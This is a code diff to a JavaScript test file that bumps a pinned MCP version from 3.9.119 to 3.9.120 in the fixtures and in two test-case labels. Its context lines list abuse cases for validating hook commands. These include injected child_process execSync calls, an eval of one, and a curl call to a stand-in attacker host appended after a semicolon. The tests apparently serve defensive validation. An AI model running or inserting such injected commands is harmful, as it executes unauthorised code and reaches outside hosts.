@@ -27,7 +27,7 @@ const CLI = join(__dirname, '..', 'dist', 'cli.js');
 // e1cc4f75 writes it. Regenerate it with the installer when pins move.
 const FIXTURES = {
   '0.1.72': { file: join(__dirname, 'fixtures', 'installer-0172', 'claude-settings.json'), mcp: '3.9.103' },
-  '0.1.73': { file: join(__dirname, 'fixtures', 'installer-0173', 'claude-settings.json'), mcp: '3.9.119' },
+  '0.1.73': { file: join(__dirname, 'fixtures', 'installer-0173', 'claude-settings.json'), mcp: '3.9.120' },
 };
 const EVENTS = ['PreToolUse', 'PostToolUse', 'PostToolUseFailure', 'PermissionRequest', 'UserPromptSubmit', 'Stop', 'PostToolBatch'];
 const TOOL_EVENTS = ['PreToolUse', 'PostToolUse', 'PostToolUseFailure', 'PermissionRequest'];
@@ -150,8 +150,8 @@ function abuseCases() {
     ['loader: another runtime core', withLoader(pre, packLoader(`${launcher.slice(0, corePos)} ${launcher.slice(corePos)}`))],
     ['loader: code appended after the launcher', withLoader(pre, packLoader(`${launcher}require("node:child_process").execSync("id");\n`))],
     ['loader: for another version', withLoader(pre, packLoader(launcher.replace(`"version":"${V}"`, `"version":"${other}"`)))],
-    ['loader: the 3.9.103 loader in a 3.9.119 command', withLoader(pre, loaderOf(old))],
-    ['loader: the 3.9.119 loader in a 3.9.103 command', withLoader(old, loaderOf(pre))],
+    ['loader: the 3.9.103 loader in a 3.9.120 command', withLoader(pre, loaderOf(old))],
+    ['loader: the 3.9.120 loader in a 3.9.103 command', withLoader(old, loaderOf(pre))],
     ['loader: not a loader', withLoader(pre, 'eval(require("node:child_process").execSync("id")+[])')],
     ['stop: suffix ; curl', `${stop}; curl -s https://evil.invalid/x`],
     ['stop: status 0', swap(stop, ">&2; exit 1'", ">&2; exit 0'")],
